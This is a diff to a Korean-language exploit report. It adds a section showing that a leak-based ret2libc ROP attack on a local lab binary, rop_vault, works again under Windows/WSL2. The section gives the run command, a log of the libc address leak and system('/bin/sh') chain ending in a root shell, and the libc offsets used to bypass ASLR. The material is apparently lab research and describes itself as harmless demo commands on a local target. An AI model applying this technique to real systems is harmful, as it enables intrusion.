@@ -114,6 +114,28 @@ Linux f39acbe993e9 7.2.12-orbstack-00394-gbecdd6130068 #1 SMP PREEMPT x86_64 GNU
   문자열(`orbstack`)이 수집 환경을 보여 준다.
 - 실행 명령은 무해한 확인용(echo·id·uname·exit)뿐이고, 대상은 로컬 rop_vault 하나뿐이다.
 
+### 같은 공격의 다른 OS 재현 (Windows/WSL2)
+
+같은 브랜치를 Windows 데스크탑에서 받아 Docker Desktop(WSL2 백엔드)의 amd64 컨테이너에서
+`bash collect/run_shell_demo.sh traces/real/attack-shell.wsl.attack.txt` 로 돌려도 셸이 떴다.
+실행 전 `SHA256SUMS` 로 rop_vault·로더·libc 해시가 일치함을 확인했다
+(로그 전문: `traces/real/attack-shell.wsl.attack.txt`):
+
+```text
+[leak] _IO_2_1_stdout_ = 0x71fafb1ba780  → libc_base = 0x71fafaf9f000
+[chain] system(0x71fafafefd00) rdi="/bin/sh"(0x404060) align=1
+payload > === PWNED BY ROP: shell is running ===
+uid=0(root) gid=0(root) groups=0(root)
+Linux 78e5a27339b3 6.18.33.1-microsoft-standard-WSL2 ... x86_64 GNU/Linux
+=== end of attacker commands ===
+```
+
+- **ASLR 독립 재현:** libc base 가 macOS(`0x7fffff598000`)와 Windows/WSL2(`0x71fafaf9f000`)에서
+  서로 다르지만, 두 환경 모두 `anchor − 0x21b780 == base`·`system == base + 0x50d00` 가
+  성립하고 셸이 떴다. leak 기반 ret2libc 라 ASLR 이 켜져 있어도 매 실행 주소만 달라질 뿐
+  재현된다.
+- no-PIE 라 `/bin/sh`(0x404060)·배너는 두 환경에서 동일하다.
+
 ---
 
 ## 결론
